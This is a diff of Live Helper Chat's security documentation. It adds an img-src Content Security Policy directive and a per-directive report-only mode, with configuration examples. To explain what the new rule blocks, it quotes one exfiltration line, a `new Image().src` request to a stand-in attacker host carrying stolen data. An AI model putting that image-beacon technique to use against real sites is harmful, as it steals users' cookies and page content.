@@ -19,7 +19,7 @@ The **Status/security checks** table automatically highlights issues sorted by s
 * **Auto login** — warns if [auto login](users/auto-login.md) is enabled, flags weak autologin secrets (fewer than 32 characters), and shows the number of predefined login links (`user/autologinconfig`).
 * **Debug output** — flags if [`debug_output`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L13) is enabled in `settings/settings.ini.php` (see [Debug](debug.md)).
 * **iFrame embedding** — warns if [`allow_iframe`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L40-L41) is enabled (which sets `SameSite=None` on session cookies) and shows the configured `allow_iframe_domain`.
-* **Content Security Policy (CSP)** — checks whether [`csp`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L42-L47) is enabled, warns if it is in `report_only` mode, and shows whether violation logging is active (see [Content Security Policy (CSP)](#content-security-policy-csp)).
+* **Content Security Policy (CSP)** — checks whether [`csp`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L42-L47) is enabled, warns if it is in `report_only` mode (or lists the directives that are report-only when `report_only` is an array), and shows whether violation logging is active (see [Content Security Policy (CSP)](#content-security-policy-csp)).
 * **Password policy** — checks minimum password length (`>= 8`), failed login attempt limit, password expiration, and login IP restriction (see [Password requirements](users/password-requirements.md), `user/passwordrequirements`).
 * **One login per account** — checks whether [`one_login_per_account`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L27) is enabled in `settings/settings.ini.php`.
 * **Back office URL** — checks whether the default `site_admin` back-office URL in [`default_admin_site_access`](https://github.com/LiveHelperChat/livehelperchat/blob/5cc78ea50bb5dcbce325f3cee61d21f7aa04e5d5/lhc_web/settings/settings.ini.default.php#L35) has been replaced with a custom site access (see [How to limit/protect back office access](#how-to-limitprotect-back-office-access)).
@@ -124,7 +124,7 @@ Set it to a length of at least 50 characters.
 Live Helper Chat sends a `Content-Security-Policy` HTTP header on private (permission-protected) and back-office routes.
 
 * `frame-ancestors 'self'` (plus `allow_iframe_domain` if configured) is sent on all permission-protected and `site_admin` routes to prevent clickjacking, together with `X-Content-Type-Options: nosniff` (prevents MIME-sniffing) and `Referrer-Policy: strict-origin-when-cross-origin` (prevents leaking admin paths, chat IDs, and query parameters in `Referer` headers).
-* On routes that require user permissions, `script-src`, `style-src`, `connect-src`, `worker-src`, `object-src`, `base-uri`, and `form-action` directives are also enforced by default to restrict where JavaScript, CSS, AJAX/WebSocket requests, Web Workers, plugins/objects, base URLs, and form submissions can be loaded from or sent to.
+* On routes that require user permissions, `script-src`, `style-src`, `connect-src`, `worker-src`, `img-src`, `object-src`, `base-uri`, and `form-action` directives are also enforced by default to restrict where JavaScript, CSS, AJAX/WebSocket requests, Web Workers, images, plugins/objects, base URLs, and form submissions can be loaded from or sent to.
 
 ### Configuration in `settings/settings.ini.php`
 
@@ -139,6 +139,7 @@ CSP is enabled by default even if the [`csp`](https://github.com/LiveHelperChat/
     'style_src' => "'self' 'unsafe-inline' https://fonts.googleapis.com",
     'connect_src' => "'self' https://maps.googleapis.com",
     'worker_src' => "'self' blob:",
+    'img_src' => "'self' data: blob: https://maps.gstatic.com https://maps.googleapis.com",
     'object_src' => "'none'",
     'base_uri' => "'self'",
     'form_action' => "'self'",
@@ -147,17 +148,54 @@ CSP is enabled by default even if the [`csp`](https://github.com/LiveHelperChat/
 
 How each setting works:
 
-* `enabled` — set to `false` to disable `script-src`, `style-src`, `connect-src`, `worker-src`, `object-src`, `base-uri`, and `form-action` (`frame-ancestors`, `X-Content-Type-Options`, and `Referrer-Policy` remain active).
-* `report_only` — set to `true` to send `script-src`, `style-src`, `connect-src`, `worker-src`, `object-src`, `base-uri`, and `form-action` in `Content-Security-Policy-Report-Only` instead of blocking (useful for troubleshooting custom extensions), while keeping `frame-ancestors` enforced in `Content-Security-Policy`.
+* `enabled` — set to `false` to disable `script-src`, `style-src`, `connect-src`, `worker-src`, `img-src`, `object-src`, `base-uri`, and `form-action` (`frame-ancestors`, `X-Content-Type-Options`, and `Referrer-Policy` remain active).
+* `report_only` — `false` (default) enforces all directives. `true` sends `script-src`, `style-src`, `connect-src`, `worker-src`, `img-src`, `object-src`, `base-uri`, and `form-action` in `Content-Security-Policy-Report-Only` instead of blocking (useful for troubleshooting custom extensions), while keeping `frame-ancestors` enforced in `Content-Security-Policy`. An array of directive keys (e.g. `['img_src']`) makes only those directives report-only. See [Report-only mode](#report-only-mode).
 * `log_violations` — enabled by default (`true`); adds `report-uri` pointing to `audit/logjserror` and stores browser CSP violation reports in the Audit log under the `csp` category (works in both enforced and `report_only` modes). Set to `false` to disable.
 * `script_src` — allows external `<script src="...">` files only from the same origin (`'self'`) and Google Maps (`https://maps.googleapis.com`). `'unsafe-inline'` and `'unsafe-eval'` are included because Live Helper Chat templates and AngularJS rely on inline scripts and expression evaluation. Any script from another domain is blocked.
 * `style_src` — allows external stylesheets only from `'self'` and `https://fonts.googleapis.com` (injected by the Google Maps JS API), while permitting inline `<style>` tags and `style="..."` attributes (`'unsafe-inline'`).
 * `connect_src` — restricts `XMLHttpRequest` (AJAX), `fetch()`, `WebSocket`, `EventSource`, and `sendBeacon()` calls to `'self'` and `https://maps.googleapis.com`.
 * `worker_src` — restricts Web Workers to `'self'` and `blob:` (required by voice message MP3/WASM encoding and the Ace editor).
+* `img_src` — restricts images (`<img>`, CSS backgrounds, `new Image()`) to `'self'`, `data:` and `blob:` URIs, plus Google Maps tiles and markers (`https://maps.gstatic.com`, `https://maps.googleapis.com`). This blocks injected markup from sending data to external hosts through image requests. If operators need to see images hosted on other domains (e.g. external images in chat or mail messages, avatars), append those origins.
 * `object_src` — defaults to `'none'` to block `<object>`, `<embed>`, and `<applet>` elements.
 * `base_uri` — defaults to `'self'` to prevent injected `<base>` tags from hijacking relative URLs.
 * `form_action` — defaults to `'self'` to prevent redirecting form submissions to external domains.
-* Setting any directive (`script_src`, `style_src`, `connect_src`, `worker_src`, `object_src`, `base_uri`, or `form_action`) to an empty string (`''`) omits that directive from the header.
+* Setting any directive (`script_src`, `style_src`, `connect_src`, `worker_src`, `img_src`, `object_src`, `base_uri`, or `form_action`) to an empty string (`''`) omits that directive from the header.
+
+### Report-only mode
+
+In report-only mode the browser does not block anything. It only reports what would have been blocked. With `log_violations` enabled, these reports are stored in the Audit log under the `csp` category, so you can see which hosts you need to allow before enforcing a rule.
+
+`report_only` accepts three kinds of values:
+
+| Value | Result |
+|---|---|
+| `false` or `[]` | All directives are enforced (default). |
+| `true` | All directives are report-only. Only `frame-ancestors` stays enforced. |
+| `['img_src', ...]` | Only the listed directives are report-only. All other directives stay enforced. |
+
+Use the same keys as in the `csp` array: `script_src`, `style_src`, `connect_src`, `worker_src`, `img_src`, `object_src`, `base_uri`, `form_action`. The dashed form (`img-src`) is also accepted.
+
+For example, to test the `img_src` rule while keeping every other rule enforced:
+
+```php
+'csp' => array(
+    'enabled' => true,
+    'report_only' => ['img_src'],
+    'log_violations' => true,
+    // ...
+),
+```
+
+Live Helper Chat then sends two headers:
+
+```text
+Content-Security-Policy: frame-ancestors 'self'; script-src ...; style-src ...; connect-src ...; worker-src ...; object-src 'none'; base-uri 'self'; form-action 'self'; report-uri /site_admin/audit/logjserror
+Content-Security-Policy-Report-Only: img-src 'self' data: blob: https://maps.gstatic.com https://maps.googleapis.com; report-uri /site_admin/audit/logjserror
+```
+
+To report on more than one directive, list them all, for example `['img_src', 'connect_src']`. When you have added the hosts you need, set `report_only` back to `false` (or `[]`) to enforce the rules again.
+
+The security overview in `system/update` shows **Report-only** when `report_only` is `true`. When it is an array, it shows **Enabled** together with the report-only directives (for example **Report-only: img-src**).
 
 ### Adding external domains
 
@@ -165,6 +203,57 @@ If your installation uses features or extensions that communicate with external 
 
 * **NodeJS / Centrifugo / WebSocket helper** on a separate subdomain or port: add its origin (for example `wss://ws.example.com`) to `connect_src`.
 * **Custom admin themes, fonts, CDNs, or extensions**: add their domains to `script_src`, `style_src`, or `connect_src` as needed.
+* **External images** (avatars, images in chat or mail messages, extension assets): add their domains to `img_src`. See [Image sources (`img_src`)](#image-sources-img_src).
+
+### Image sources (`img_src`)
+
+By default, the back office can load images only from these sources:
+
+```php
+'img_src' => "'self' data: blob: https://maps.gstatic.com https://maps.googleapis.com",
+```
+
+* `'self'` — images served by your Live Helper Chat installation (uploaded files, user photos, theme images).
+* `data:` and `blob:` — inline images and images created in the browser (pasted screenshots, image previews, canvas exports).
+* `https://maps.gstatic.com` and `https://maps.googleapis.com` — Google Maps tiles and markers (online visitors map).
+
+This rule also blocks a common way of stealing data through injected HTML. If an attacker manages to inject markup into an admin page, they cannot send cookies or page content to their own server using `new Image().src = 'https://attacker.example/?data=...'`. Script tags and `fetch()` calls to external hosts are already blocked by `script_src` and `connect_src`.
+
+Images from other hosts do not load in the back office. Examples are `[img]` tags pointing to external URLs, remote images in mail messages, Gravatar or other external avatars. The browser shows a broken image, and the violation is logged in the Audit log under the `csp` category when `log_violations` is enabled.
+
+#### Allowing specific hosts
+
+Append the domains you need, keeping the default sources:
+
+```php
+'img_src' => "'self' data: blob: https://maps.gstatic.com https://maps.googleapis.com https://secure.gravatar.com https://cdn.example.com",
+```
+
+Wildcards for subdomains are supported, for example `https://*.example.com`.
+
+#### Allowing images from any host
+
+If operators need to see images from arbitrary domains (for example, images embedded in incoming e-mails), allow all hosts. `*` matches network URLs only, so keep `data:` and `blob:`:
+
+```php
+'img_src' => "* data: blob:",
+```
+
+To allow any host over HTTPS only:
+
+```php
+'img_src' => "'self' https: data: blob:",
+```
+
+You can also remove the restriction completely by omitting the directive:
+
+```php
+'img_src' => '',
+```
+
+:::warning
+Allowing images from any host makes injected markup able to send data to external servers through image requests again. Prefer listing specific hosts. If you are unsure what to allow, set `'report_only' => ['img_src']` for a while (only `img-src` becomes report-only, other directives stay enforced) and check which image hosts appear in the Audit log under the `csp` category.
+:::
 
 ### Per-view CSP rules in `module.php`
 
